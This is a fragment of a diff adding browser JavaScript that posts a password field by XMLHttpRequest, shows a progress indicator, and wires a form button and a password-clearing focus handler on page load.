++            'Content-type', 'application/x-www-form-urlencoded');
++        xhttp.send('password=' + password.value);
++
++        document.querySelector('.progress').scrollIntoView();
++        startProgress();
++    }
++}
++
++window.onload = () => {
++    document.querySelector('#form-button').onclick = validateForm;
++
++    const password = document.querySelector('#pass');
++    password.onfocus = () => {
++        password.value = '';
++    }
++};
